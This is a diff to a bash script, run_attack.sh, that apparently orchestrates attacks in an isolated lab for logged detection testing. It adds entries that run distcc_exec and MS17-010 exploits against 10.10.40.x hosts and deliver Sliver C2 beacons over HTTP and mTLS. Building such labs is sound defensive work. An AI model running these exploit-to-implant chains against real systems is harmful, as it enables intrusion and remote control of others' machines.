@@ -17,7 +17,7 @@ set -e
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 ATTACK_LOG="${ATTACK_LOG:-${SCRIPT_DIR}/attack_log.csv}"
 RESULTS_BASE="${RESULTS_BASE:-${SCRIPT_DIR}/results}"
-SCRIPTS_DIR="${SCRIPT_DIR}/scripts"
+SCRIPTS_DIR="${SCRIPTS_DIR:-${SCRIPT_DIR}/scripts}"
 WORDLISTS_DIR="${SCRIPT_DIR}/wordlists"
 MSF_DIR="${SCRIPT_DIR}/metasploit"
 
@@ -81,6 +81,7 @@ print_help() {
     echo "Example:"
     echo "  ./run_attack.sh web_sqli_union \"Testing DVWA with low security\""
     echo "  ./run_attack.sh --yes --campaign-id CAMP-001 recon_syn \"Automated\""
+    echo "  ./run_attack.sh --yes sliver_http_distcc   # real Sliver C2 over an exploit chain"
     echo ""
     echo "  See attacks/FRAMEWORKS.md to add a new attack framework"
 }
@@ -142,6 +143,10 @@ list_attacks() {
     echo "  c2_beacon_dns       - DNS beaconing"
     echo "  c2_exfil_http       - HTTP exfiltration"
     echo "  c2_jitter           - Jittered beacon intervals"
+    echo ""
+    echo -e "${YELLOW}Real C2 (Sliver, VLAN 40):${NC}"
+    echo "  sliver_http_distcc  - distcc_exec -> Sliver HTTP beacon (MS3-Linux 10.10.40.20)"
+    echo "  sliver_mtls_ms17    - ms17_010_psexec -> Sliver mTLS beacon (MS3-Win 10.10.40.21)"
     echo ""
     echo -e "${YELLOW}SMB/NetBIOS Attacks:${NC}"
     echo "  smb_enum            - SMB share/user enumeration"
@@ -517,7 +522,7 @@ run_framework_attack() {
     confirm_for_target "$target_ip"
     local started; started=$(date -u +%Y-%m-%dT%H:%M:%SZ)
     local rc=0
-    timeout "$timeout_s" "$@" > >(tee "$rdir/output.log") 2>&1 || rc=$?
+    SLIVER_RESULTS="$rdir" timeout "$timeout_s" "$@" > >(tee "$rdir/output.log") 2>&1 || rc=$?
     local success=false; [[ "$rc" == 0 ]] && success=true
     local timed_out=false; [[ "$rc" == 124 ]] && timed_out=true
     log_complete "$attack_id" "$category" "$subcategory" "$technique" "$tool" "$target_ip" "$target_port" "$service" "$success" "$notes"
@@ -973,6 +978,22 @@ case "$ATTACK_TYPE" in
         ;;
     c2_jitter)
         run_c2_beacon "jitter" "$NOTES"
+        ;;
+
+    # =========================================================================
+    # Real C2 (Sliver implant delivered over an MSF exploit chain -> VLAN 40)
+    # =========================================================================
+    sliver_http_distcc)
+        RUN_ID="$(date +%s)$RANDOM"
+        run_framework_attack c2 http T1071.001 sliver 10.10.40.20 3632 distcc \
+            "transport=http exploit=distcc_exec run_id=$RUN_ID" 600 \
+            -- "$SCRIPTS_DIR/sliver_c2.sh" http distcc_exec 10.10.40.20 3632 linux "$RUN_ID"
+        ;;
+    sliver_mtls_ms17)
+        RUN_ID="$(date +%s)$RANDOM"
+        run_framework_attack c2 mtls T1071.004 sliver 10.10.40.21 445 smb \
+            "transport=mtls exploit=ms17_010 run_id=$RUN_ID" 600 \
+            -- "$SCRIPTS_DIR/sliver_c2.sh" mtls ms17_010 10.10.40.21 445 windows "$RUN_ID"
         ;;
 
     # =========================================================================
